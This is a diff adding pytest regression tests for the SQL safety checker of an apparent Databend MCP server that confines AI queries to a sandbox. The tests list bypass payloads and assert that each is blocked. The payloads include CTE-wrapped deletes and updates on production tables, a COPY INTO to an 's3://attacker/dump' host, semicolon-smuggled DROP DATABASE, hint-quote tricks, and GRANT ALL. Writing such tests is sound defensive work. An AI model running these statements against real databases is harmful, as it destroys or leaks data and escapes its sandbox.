@@ -2,11 +2,12 @@
 
 import pytest
 from mcp_databend.safety import (
+    SANDBOX_PREFIX,
+    SESSION_ID,
+    SafetyResult,
+    _check_read_only,
     check_sql_safety,
     get_session_prefix,
-    SESSION_ID,
-    SANDBOX_PREFIX,
-    SafetyResult,
 )
 
 
@@ -707,3 +708,254 @@ class TestSQLStandardization:
         sql = "INSERT/*comment*/INTO production.users VALUES (1)"
         result = check_sql_safety(sql)
         assert result.allowed is False
+
+
+class TestCTESandboxBypass:
+    """Regression tests for WITH (CTE) write bypasses on non-sandbox objects."""
+
+    @pytest.mark.parametrize(
+        ("sql", "expected_op", "expected_target"),
+        [
+            (
+                "WITH c AS (SELECT 1) DELETE FROM prod_t1 WHERE v = 1",
+                "DELETE blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 1) DELETE FROM prod_t1",
+                "DELETE blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 1) UPDATE prod_t1 SET v = 20 WHERE v = 2",
+                "UPDATE blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 9 AS x) INSERT INTO prod_t1 SELECT x FROM c",
+                "INSERT blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 9 AS x) INSERT OVERWRITE prod_t1 SELECT x FROM c",
+                "INSERT blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 9 AS x) INSERT INTO TABLE prod_t1 SELECT x FROM c",
+                "INSERT blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 1) COPY INTO prod_t1 FROM @stage/data.csv",
+                "COPY INTO blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 1 AS id) "
+                "MERGE INTO prod_t1 USING c ON prod_t1.id = c.id",
+                "MERGE INTO blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH c AS (SELECT 1) REPLACE INTO prod_t1 SELECT * FROM c",
+                "REPLACE INTO blocked",
+                "prod_t1",
+            ),
+            (
+                "WITH RECURSIVE c(n) AS "
+                "(SELECT 1 UNION ALL SELECT n + 1 FROM c WHERE n < 3) "
+                "DELETE FROM production.users WHERE id IN (SELECT n FROM c)",
+                "DELETE blocked",
+                "production",
+            ),
+            (
+                "WITH a(x) AS MATERIALIZED (SELECT 1), "
+                "b AS NOT MATERIALIZED (SELECT x FROM a) "
+                "UPDATE production.users SET active = false",
+                "UPDATE blocked",
+                "production",
+            ),
+        ],
+    )
+    def test_cte_prefixed_writes_to_non_sandbox_blocked(
+        self, sql, expected_op, expected_target
+    ):
+        assert _check_read_only(sql, get_session_prefix()) is None
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+        assert expected_op in result.reason
+        assert expected_target in result.reason
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            "WITH c AS (SELECT * FROM prod_t1) COPY INTO 's3://attacker/dump' FROM c",
+            "WITH c AS (SELECT * FROM prod_t1) COPY INTO @prod_stage FROM c",
+            "WITH c AS (DELETE FROM prod_t1) SELECT * FROM c",
+            "WITH c AS (INSERT INTO prod_t1 VALUES (1)) SELECT 1",
+            "SELECT 1 UNION ALL WITH c AS (SELECT 1) DELETE FROM prod_t1",
+        ],
+    )
+    def test_cte_exfiltration_and_modifying_cte_bodies_blocked(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+
+    def test_cte_insert_into_sandbox_reading_non_sandbox_blocked(self):
+        prefix = get_session_prefix()
+        sql = (
+            f"WITH c AS (SELECT * FROM production.users) "
+            f"INSERT INTO {prefix}db.t SELECT * FROM c"
+        )
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+        assert "non-sandbox" in result.reason
+
+    def test_cte_pure_sandbox_dml_allowed(self):
+        prefix = get_session_prefix()
+        for sql in [
+            f"WITH c AS (SELECT 1 AS x) INSERT INTO {prefix}db.t SELECT x FROM c",
+            (
+                f"WITH c AS (SELECT * FROM {prefix}db.src) "
+                f"INSERT INTO {prefix}db.dst SELECT * FROM c"
+            ),
+            (
+                f"WITH c AS (SELECT 1 AS id) "
+                f"DELETE FROM {prefix}db.t WHERE id IN (SELECT id FROM c)"
+            ),
+        ]:
+            result = check_sql_safety(sql)
+            assert result.allowed is True
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            (
+                "WITH RECURSIVE cte(n) AS "
+                "(SELECT 1 UNION ALL SELECT n + 1 FROM cte WHERE n < 5) "
+                "SELECT * FROM cte"
+            ),
+            (
+                "WITH a(x) AS MATERIALIZED (SELECT 1), "
+                "b AS (SELECT x FROM a) SELECT * FROM b"
+            ),
+            (
+                "WITH a AS (SELECT 'DELETE FROM prod' AS msg, "
+                "REPLACE(name, 'a', 'b') AS clean, "
+                "TRUNCATE(3.14, 1) AS num FROM production.users) SELECT * FROM a"
+            ),
+            "(WITH c AS (SELECT 1) SELECT * FROM c) UNION ALL (SELECT 2)",
+        ],
+    )
+    def test_legitimate_cte_read_queries_allowed(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is True
+
+
+class TestStructuralBypassHardening:
+    """Tests for multi-statement, literal/hint smuggling, wrapper, and DDL bypasses."""
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            "SELECT 1; DELETE FROM production.users",
+            "SHOW TABLES; DROP DATABASE production",
+            "WITH c AS (SELECT 1) SELECT * FROM c; TRUNCATE TABLE production.users",
+        ],
+    )
+    def test_multi_statement_smuggling_blocked(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+        assert "Multiple SQL statements" in result.reason
+
+    def test_single_trailing_semicolon_allowed(self):
+        result = check_sql_safety("SELECT * FROM production.users;")
+        assert result.allowed is True
+
+    def test_string_literal_ddl_smuggling_blocked(self):
+        prefix = get_session_prefix()
+        sql = (
+            f"DELETE FROM production.users "
+            f"WHERE note = 'CREATE TABLE {prefix}t (id INT)'"
+        )
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+        assert "DELETE blocked" in result.reason
+
+    def test_optimizer_hint_quote_differential_blocked(self):
+        sql = (
+            "WITH c AS (SELECT /*+ SET_VAR(timezone='*/ ) SELECT 1 --') */ 1) "
+            "DELETE FROM production.users"
+        )
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+        assert "DELETE blocked" in result.reason
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            "SELECT 'unclosed",
+            "SELECT /* unclosed comment",
+            "SELECT /*+ unclosed hint",
+            "WITH c AS (SELECT 1 DELETE FROM production.users",
+            "WITH c AS SELECT 1",
+        ],
+    )
+    def test_malformed_sql_fails_closed(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            "EXPLAIN ANALYZE DELETE FROM production.users",
+            (
+                "EXPLAIN ANALYZE PARTIAL "
+                "WITH c AS (SELECT 1) UPDATE production.users SET x = 1"
+            ),
+            "EXPLAIN PERF (events='cpu') DELETE FROM production.users",
+            "EXPLAIN DELETE FROM production.users",
+            "SETTINGS (max_threads = 1) DELETE FROM production.users",
+            (
+                "SETTINGS (max_threads = 1) "
+                "WITH c AS (SELECT 1) DELETE FROM production.users"
+            ),
+        ],
+    )
+    def test_explain_and_settings_wrappers_block_writes(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is False
+
+    @pytest.mark.parametrize(
+        "sql",
+        [
+            "EXPLAIN ANALYZE SELECT * FROM production.users",
+            "EXPLAIN (LOGICAL, OPTIMIZED) WITH c AS (SELECT 1) SELECT * FROM c",
+            "SETTINGS (max_threads = 1) SELECT * FROM production.users",
+        ],
+    )
+    def test_explain_and_settings_wrappers_allow_reads(self, sql):
+        result = check_sql_safety(sql)
+        assert result.allowed is True
+
+    def test_quoted_identifier_and_nested_ddl_bypasses_blocked(self):
+        prefix = get_session_prefix()
+        blocked_sqls = [
+            f"CREATE TASK {prefix}t AS INSERT INTO `production`.`users` VALUES (1)",
+            f'CREATE TASK {prefix}t AS INSERT INTO "production"."users" VALUES (1)',
+            f"CREATE TASK {prefix}t AS DROP DATABASE production",
+            f"CREATE TASK {prefix}t AS TRUNCATE TABLE production.users",
+            (
+                f"INSERT INTO {prefix}db.dst "
+                f"SELECT * FROM {prefix}db.src, production.users"
+            ),
+            f"ALTER TABLE {prefix}db.t SWAP WITH production.users",
+            f"ALTER TABLE {prefix}db.t RENAME TO production.users",
+            f"GRANT ALL ON *.* TO {prefix}user",
+            f"GRANT SUPER TO {prefix}user",
+            f"DELETE FROM {prefix}cat.production.users",
+            "DELETE FROM default.production.users",
+        ]
+        for sql in blocked_sqls:
+            result = check_sql_safety(sql)
+            assert result.allowed is False, f"Expected blocked for SQL: {sql}"
